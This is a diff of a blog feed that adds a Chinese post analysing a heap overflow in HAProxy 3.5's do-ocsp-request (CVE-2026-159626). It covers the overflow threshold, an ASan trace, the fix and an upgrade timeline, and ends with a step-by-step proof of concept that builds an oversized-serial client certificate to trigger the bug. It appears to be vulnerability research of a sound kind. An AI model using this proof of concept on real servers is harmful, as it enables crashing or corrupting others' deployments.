+<p>那 75 字节由 5 个 SEQUENCE 头（20）、 <code>hashAlgorithm</code>  的  <code>sha1 + NULL</code>  AlgID（11）、 <code>issuerNameHash</code>  OCTET STRING（20+2=22）和  <code>issuerKeyHash</code>  OCTET STRING（20+2=22）组成。serialNumber 是这条 ASN.1 结构里唯一能变长的字段：内容 N 字节时，INTEGER 的 TLV 头是 4 字节（ <code>02 82 xx xx</code> ），如果首字节 ≥ 0x80 还要补一个 0x00 前导，于是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">首字节 &lt; 0x80：INTEGER DER = 4 + N</span><br><span class="line">首字节 ≥ 0x80：INTEGER DER = 5 + N</span><br></pre></td></tr></table></figure>
+<p>目标缓冲是  <code>get_trash_chunk()</code>  给的线程本地 16,384 字节堆块（ <code>my_realloc2(trash_buf1, bufsize)</code> ，两个缓冲交替使用， <code>trash_size = global.tune.bufsize</code>  默认 16,384）。 <code>struct buffer</code>  只记录 data 和 size，编码函数  <code>i2d_OCSP_REQUEST()</code>  根本不收长度参数 —— 它只会一路往后写，写 16,385 字节就真的写 16,385 字节。</p>
+<p>3.5.1 的写法只有一行：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">bin_request-&gt;data = i2d_OCSP_REQUEST(ocsp, &amp;outbuf);</span><br><span class="line"><span class="keyword">if</span> (b_data(bin_request) &lt;= <span class="number">0</span>) &#123; ... &#125;</span><br></pre></td></tr></table></figure>
+<p><code>i2d_OCSP_REQUEST()</code>  返回的是  <code>int</code> ，赋给  <code>buffer.data</code> （ <code>size_t</code> ）时，出错返回的 -1 会变成  <code>SIZE_MAX</code> ，后面那句  <code>b_data(...) &lt;= 0</code>  是拿无符号数跟 0 比，永远为假，错误路径直接绕过。要等写完了，才去判断  <code>b_data(bin_request) + b_data(req_url) &lt; 0xff</code>  决定走 GET 还是 POST。</p>
+<h2 id="阈值实测同一张证书差一个首字节就跨过边界"><a class="anchor" href="#阈值实测同一张证书差一个首字节就跨过边界">#</a> 阈值实测：同一张证书，差一个首字节就跨过边界</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798230354013-2oej5-fig2_threshold.png" alt="DER 阈值对照表" /></p>
+<p>用 OpenSSL 3.5.7 签一批只差 serial 长度的客户端证书，先离线用  <code>openssl ocsp -reqout</code>  量出 DER 长度，再上 ASan 版 HAProxy 3.5.1 打一遍，得到这张对照表：</p>
+<table>
+<thead>
+<tr>
+<th>serial 内容</th>
+<th>首字节</th>
+<th>补 0x00</th>
+<th>INTEGER DER</th>
+<th>OCSP_REQUEST</th>
+<th>越界</th>
+<th>3.5.1 ASan</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>16,305</td>
+<td>0x01</td>
+<td>否</td>
+<td>16,309</td>
+<td>16,384</td>
+<td>0（刚好占满）</td>
+<td>不崩</td>
+</tr>
+<tr>
+<td>16,306</td>
+<td>0x01</td>
+<td>否</td>
+<td>16,310</td>
+<td>16,385</td>
+<td>+1</td>
+<td>崩 1 字节</td>
+</tr>
+<tr>
+<td>16,304</td>
+<td>0xa1</td>
+<td>是</td>
+<td>16,309</td>
+<td>16,384</td>
+<td>0（刚好占满）</td>
+<td>不崩</td>
+</tr>
+<tr>
+<td>16,305</td>
+<td>0xa1</td>
+<td>是</td>
+<td>16,310</td>
+<td>16,385</td>
+<td>+1</td>
+<td>崩 1 字节</td>
+</tr>
+<tr>
+<td>20,000</td>
+<td>0x01</td>
+<td>否</td>
+<td>20,004</td>
+<td>20,079</td>
+<td>+3,695</td>
+<td>崩</td>
+</tr>
+<tr>
+<td>32,768</td>
+<td>0x01</td>
+<td>否</td>
+<td>32,772</td>
+<td>32,847</td>
+<td>+16,463</td>
+<td>崩</td>
+</tr>
+</tbody>
+</table>
+<p>阈值只看「serial 的 DER 值长度（含 0x00 前导）」：值长度 16,305 → 16,384 恰好塞满；≥ 16,306 → 溢出，溢出量 = 值长度 − 16,305。换成内容字节数，就是 0x01 开头 16,305 不崩、16,306 崩 1 字节；0xa1 开头 16,304 不崩、16,305 崩 1 字节。所以只看「内容字节数」会出现 16,304 和 16,305 两种写法，差的正是这个前导 0x00。</p>
+<p><code>tune.bufsize</code>  不是常量：在  <code>global</code>  里写  <code>tune.bufsize 32768</code>  重跑，16,306 和 20,000 字节的证书都不崩了，换成 32,768 字节 serial（DER 32,847）又崩。阈值随 bufsize 同步移动，这个特性在 3.5 里没有 16KB 下限保护。</p>
+<h2 id="asan-现场崩溃在-openssl-的-integer-编码里"><a class="anchor" href="#asan-现场崩溃在-openssl-的-integer-编码里">#</a> ASan 现场：崩溃在 OpenSSL 的 INTEGER 编码里</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798230357876-45nao-fig3_compare.png" alt="3.5.1 ASan 报告与 3.5.2 对照" /></p>
+<p>把 HAProxy 3.5.1 和 OpenSSL 3.5.7 都用  <code>-fsanitize=address</code>  编成静态链接，拿 16,306 字节 serial 的证书打  <code>do-ocsp-request</code> ，ASan 立刻报：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">==ERROR: AddressSanitizer: heap-buffer-overflow</span><br><span class="line">WRITE of size 1 at 0x5290000e0200 thread T0</span><br><span class="line">0x5290000e0200 is located 0 bytes after 16384-byte region [0x5290000dc200,0x5290000e0200)</span><br><span class="line">    #0 twos_complement              crypto/asn1/a_int.c:92</span><br><span class="line">    #1 i2c_ibuf                     crypto/asn1/a_int.c:142</span><br><span class="line">    #2 ossl_i2c_ASN1_INTEGER        crypto/asn1/a_int.c:209</span><br><span class="line">    #3 asn1_ex_i2c                  crypto/asn1/tasn_enc.c:601</span><br><span class="line">    #4 asn1_i2d_ex_primitive        crypto/asn1/tasn_enc.c:506</span><br><span class="line">    #5 ASN1_item_ex_i2d             crypto/asn1/tasn_enc.c:104</span><br><span class="line">    #6 asn1_set_seq_out             crypto/asn1/tasn_enc.c:426</span><br><span class="line">    #7 i2d_OCSP_REQUEST             crypto/ocsp/ocsp_asn.c:53</span><br><span class="line">    #8 ssl_ocsp_create_request_details  src/ssl_ocsp.c:867</span><br><span class="line">    #9 http_req_get_intercept_rule  src/http_ana.c:2984</span><br><span class="line">   #10 http_process_req_common      src/http_ana.c:435</span><br><span class="line">   #11 process_stream               src/stream.c:2268</span><br><span class="line">allocated by: my_realloc2 -&gt; alloc_trash_buffers_per_thread (src/chunk.c:251)</span><br></pre></td></tr></table></figure>
+<div class="note info">
+<p>这里有个值得单独说的坑：<strong>只给 HAProxy 加 ASan 是抓不到这次越界的</strong>。 <code>i2d_OCSP_REQUEST()</code>  的写在 libcrypto 内部，系统自带的 libcrypto 没插桩，redzone 对它不存在，程序只会安安静静把相邻堆数据改掉；必须把 OpenSSL 也用同样参数编成静态库、让 HAProxy 静态链进去，ASan 才会在  <code>twos_complement()</code>  里当场抓住。另一个坑是 HAProxy 3.5 的 Makefile 已经把  <code>DEBUG_CFLAGS</code>  标成废弃并直接忽略（ <code>no longer used and will be ignored</code> ），要传  <code>CFLAGS=&quot;-fsanitize=address -fno-omit-frame-pointer -g&quot;</code>  加  <code>LDFLAGS=&quot;-fsanitize=address&quot;</code> ，否则只会链上 libasan 而没有任何插桩。</p>
+</div>
+<p>读这个报告时有个细节容易被带偏：ASan 报的地址是 serial 的最后一个字节，不是「第一个越界字节」。OpenSSL 的  <code>twos_complement()</code>  在  <code>a_int.c</code>  里是从编码区末尾往前填的（注释写着 Begin at the end of the encoding），所以它先写到 outbuf+16384（越界 1 字节时正好落在这里），serial 再大一些时先碰到的是更靠后的字节 —— 比如 20,000 字节的 serial 会先在 outbuf+20078 处报错，ASan 原文写成「402 bytes to the left of 16384-byte region」，指的是它旁边那块 16,384 字节区域，而不是说写到了缓冲前面。判断越界量还是用 DER 长度减 16,384 最稳。</p>
+<p>同一张证书换 3.5.2：不崩，HTTP 200， <code>ocsp_status=unknown reason=1</code> （ <code>OCSP_CHECK_ERR_VERIFY_FAILED</code> ）。修后的边界很明确：只置 status-var /reason-var，不创建 httpclient、不发任何出站请求，连接也照常放行（ <code>do-ocsp-request</code>  这个 action 本身 never denies，要拒绝得自己写  <code>http-request deny unless &#123; var(txn.ocsp_status) -m str good &#125;</code> ）。作为对照，一张正常小证书在没起 OCSP responder 时返回  <code>reason=7</code> （ <code>OCSP_CHECK_ERR_NO_RESPONSE</code> ），小证书照常走 httpclient。3.5.1 在溢出后还会接着走错路： <code>b_data(bin_request)</code>  是 16,385，POST 分支里的  <code>chunk_cpy(req_body, bin_request)</code>  发现源比目标大直接返回 0（不拷贝），旧代码却照样置  <code>errcode = 0</code> ，于是  <code>req_body</code>  为空、请求按 GET 发出去 —— 日志里能看到一条光秃秃的  <code>GET http://…/ocsp HTTP/1.1</code> 。溢出不崩的时候，语义也已经坏了。</p>
+<h2 id="补丁在修什么"><a class="anchor" href="#补丁在修什么">#</a> 补丁在修什么</h2>
+<p>3.5.2 的改动集中在  <code>ssl_ocsp_create_request_details()</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">len = i2d_OCSP_REQUEST(ocsp, <span class="literal">NULL</span>);</span><br><span class="line"><span class="keyword">if</span> (len &lt;= <span class="number">0</span> || (<span class="keyword">size_t</span>)len &gt; b_size(bin_request)) &#123;</span><br><span class="line">    memprintf(err, <span class="string">&quot;%si2d_OCSP_REQUEST() error or request too large\n&quot;</span>,</span><br><span class="line">              (err &amp;&amp; *err) ? *err : <span class="string">&quot;&quot;</span>);</span><br><span class="line">    <span class="keyword">goto</span> end;</span><br><span class="line">&#125;</span><br><span class="line">len = i2d_OCSP_REQUEST(ocsp, &amp;outbuf);</span><br><span class="line">...</span><br><span class="line">bin_request-&gt;data = len;</span><br><span class="line">...</span><br><span class="line"><span class="keyword">if</span> (chunk_cpy(req_body, bin_request))</span><br><span class="line">    errcode = <span class="number">0</span>;</span><br></pre></td></tr></table></figure>
+<p>四件事一起修了：先  <code>i2d(NULL)</code>  量长度再比  <code>b_size()</code> ；用有符号  <code>int</code>  接返回值并检查； <code>chunk_cpy</code>  的返回值终于被看； <code>memprintf</code>  里对  <code>err</code>  解引用前先判 NULL—— 旧代码的两处调用都传  <code>err=NULL</code> ，一旦出错走  <code>*err ? *err : &quot;&quot;</code>  就是空指针解引用。</p>
+<p>顺带一提，这个函数有两个调用点。一个是  <code>ocsp-update</code>  定时更新（从管理员配置的  <code>crt</code>  里取 CertID），另一个才是客户端证书路径。前者 CertID 来自管理员自己配置的证书，serial 不可由远端控制，所以只有  <code>do-ocsp-request</code>  这一条是远程可达的。补丁修完之后也只卡「整条请求 ≤ bufsize」， <code>OCSP_MAX_CERTID_ASN1_LENGTH</code> （128）这个常量在这条链上从头到尾都没被检查过。</p>
+<h2 id="serialnumber-能有多长20-字节是合规要求不是解析上限"><a class="anchor" href="#serialnumber-能有多长20-字节是合规要求不是解析上限">#</a> serialNumber 能有多长：20 字节是合规要求，不是解析上限</h2>
+<p>RFC 5280 要求 CA 签发的 serial 不超过 20 个字节，但这是对 CA 的合规约束，不是 OpenSSL 解析或签发的硬上限。实测用  <code>openssl x509 -req -set_serial 0x…</code>  能签出 16,306、20,000、32,768 甚至 60,000 字节 serial 的证书，HAProxy 的  <code>verify required</code>  也照单全收（只要 issuer 在  <code>issuers-chain-path</code>  里）。所以：</p>
+<ul>
+<li>公网 CA 不会给攻击者签这种证书 → 这条漏洞打不了「任意公网用户」；触发需要一张由前端信任的 CA 签出的超长 serial 证书（比如企业内部私有 CA 签发的），或前端开了宽松校验；</li>
+<li>HAProxy 没有调用  <code>SSL_CTX_set_max_cert_list()</code> ，OpenSSL 默认的  <code>SSL_MAX_CERT_LIST_DEFAULT</code>  是 100 KB，这就是单张证书的天花板。16.3 KB 的阈值只用到大约六分之一，60,000 字节的 serial 对应 DER 60,079，越界约 43.7 KB；</li>
+<li>越界字节就是 serial 尾部，长度随 N 线性增长，不是「只多 1 字节」那么温柔。</li>
+</ul>
+<h2 id="时间线与-lts-分支"><a class="anchor" href="#时间线与-lts-分支">#</a> 时间线与 LTS 分支</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798230697670-9q43g-fig4_timeline.png" alt="时间线与 LTS 回移植矩阵" /></p>
+<ul>
+<li>2026-10-14：3.5-dev9 引入  <code>do-ocsp-request</code> ；</li>
+<li>2026-12-02：3.5.0 发布，带漏洞；</li>
+<li>2026-12-17：3.5.1，仍未修；</li>
+<li>2026-12-23：首个修复版 3.5.2 / 3.4.11 / 3.3.21 / 3.2.30 / 3.0.34 / 2.8.35 同一天发布，CHANGELOG 里都有同一行  <code>BUG/MEDIUM: ssl-ocsp: check OCSP_REQUEST size before encoding into trash</code> （上一版 3.5.1 / 3.4.10 / 3.3.20 / 3.2.29 / 3.0.33 / 2.8.34；其中 3.2.31、3.0.35 是同日追加 QUIC 修复的后续版，也包含该修复）；</li>
+<li>2026-12-25 02:51 UTC：CVE-2026-159626 公开，GHSA-hvvh-mm6h-xch9，CNA 是 VulnCheck；HAProxy 自己 12 月的两份安全公告里都没收录这一条。</li>
+</ul>
+<p>更老的 3.1.17（2026/03）、2.9.15（2025/03）、2.7.12（2024/04）已经停更、没有回移植，2.6.39 里连  <code>OCSP_REQUEST</code>  相关代码都没有。老分支虽然也打了同一个补丁，但 3.4.11 / 3.3.21 / 3.2.30 / 3.0.34 / 2.8.35（3.2.31 / 3.0.35 同）的  <code>ssl_ocsp.c</code>  里  <code>do-ocsp-request</code>  是 0 命中 —— 这个 action 只有 3.5 分支才有。老分支里  <code>ssl_ocsp_create_request_details()</code>  只被  <code>ocsp-update</code>  调用，CertID 来自管理员配置的证书，远端控制不了 serial。所以那批回移植属于防御性同步，不构成远程攻击面；真正要紧急处理的是 3.5.0 / 3.5.1、且开了  <code>do-ocsp-request</code>  的部署。</p>
+<h2 id="最小复现"><a class="anchor" href="#最小复现">#</a> 最小复现</h2>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 1) CA 与服务器证书略；签一张 16,306 字节 serial 的客户端证书（0x01 开头，不补 0x00）</span></span><br><span class="line">python3 - &lt;&lt;<span class="string">&#x27;EOF&#x27;</span></span><br><span class="line">import random; random.seed(7)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&#x27;01&#x27;</span> + <span class="string">&#x27;&#x27;</span>.join(<span class="string">&#x27;%02x&#x27;</span> % random.randrange(1, 256) <span class="keyword">for</span> _ <span class="keyword">in</span> range(16305)))</span><br><span class="line">EOF</span><br><span class="line"><span class="comment"># 记下输出为 HEX，然后：</span></span><br><span class="line">openssl req -newkey rsa:2048 -nodes -keyout client.key -out client.csr -subj <span class="string">&quot;/CN=ocsp-client&quot;</span></span><br><span class="line">cat &gt; client.ext &lt;&lt;<span class="string">&#x27;EOF&#x27;</span></span><br><span class="line">basicConstraints=CA:FALSE</span><br><span class="line">keyUsage=digitalSignature</span><br><span class="line">extendedKeyUsage=clientAuth</span><br><span class="line">subjectKeyIdentifier=<span class="built_in">hash</span></span><br><span class="line">authorityKeyIdentifier=keyid</span><br><span class="line">authorityInfoAccess=OCSP;URI:http://127.0.0.1:18080/ocsp</span><br><span class="line">EOF</span><br><span class="line">openssl x509 -req -<span class="keyword">in</span> client.csr -CA ca.crt -CAkey ca.key \</span><br><span class="line">  -set_serial 0x<span class="variable">$HEX</span> -out client.crt -days 365 -extfile client.ext</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) HAProxy 3.5.1（ASan + ASan 版 OpenSSL 静态链接）配置</span></span><br><span class="line"><span class="comment"># global: issuers-chain-path /etc/haproxy/issuers  (放 ca.crt)</span></span><br><span class="line"><span class="comment"># frontend: bind 127.0.0.1:8443 ssl crt server.pem ca-file ca.crt verify required</span></span><br><span class="line"><span class="comment">#           http-request do-ocsp-request status-var txn.ocsp_status</span></span><br><span class="line"><span class="comment"># 3) 打一发</span></span><br><span class="line"><span class="built_in">printf</span> <span class="string">&#x27;GET / HTTP/1.0\r\n\r\n&#x27;</span> | openssl s_client -connect 127.0.0.1:8443 \</span><br><span class="line">  -cert client.crt -key client.key -CAfile ca.crt -quiet</span><br></pre></td></tr></table></figure>
+<p>16,305 字节的证书（同样的 0x01 开头）不会崩，16,306 字节的崩在  <code>ssl_ocsp.c:867</code> ；把 serial 首字节改成 0xa1，阈值前移到 16,305。</p>
+<h2 id="收尾"><a class="anchor" href="#收尾">#</a> 收尾</h2>
+<p>对运维来说结论很直接：跑 3.5.0 / 3.5.1 且配置里同时出现  <code>do-ocsp-request</code>  的，升到 3.5.2；暂时升不了的，先摘掉  <code>do-ocsp-request</code> ，或者确认签发客户端证书的 CA 不会签出超过 20 字节的 serial（RFC 5280 的合规线恰好把这条攻击面挡住）。对写代码的人来说，这个 bug 的教训也不新鲜： <code>i2d_*()</code>  这类 OpenSSL 序列化函数不知道目标缓冲多大，凡是写进固定大小  <code>trash chunk</code>  的路径，都得先  <code>i2d(obj, NULL)</code>  量一次长度 —— 补丁做的正是这件事。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-159626</tag>
+        <tag>HAProxy</tag>
+        <tag>OCSP</tag>
+        <tag>堆溢出</tag>
+        <tag>ASan</tag>
       </tags>
   </entry>
   <entry>
@@ -2195,8 +2478,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>ASan</tag>
         <tag>漏洞分析</tag>
+        <tag>ASan</tag>
         <tag>Proxmox</tag>
         <tag>spiceterm</tag>
         <tag>CVE-2026-157312</tag>
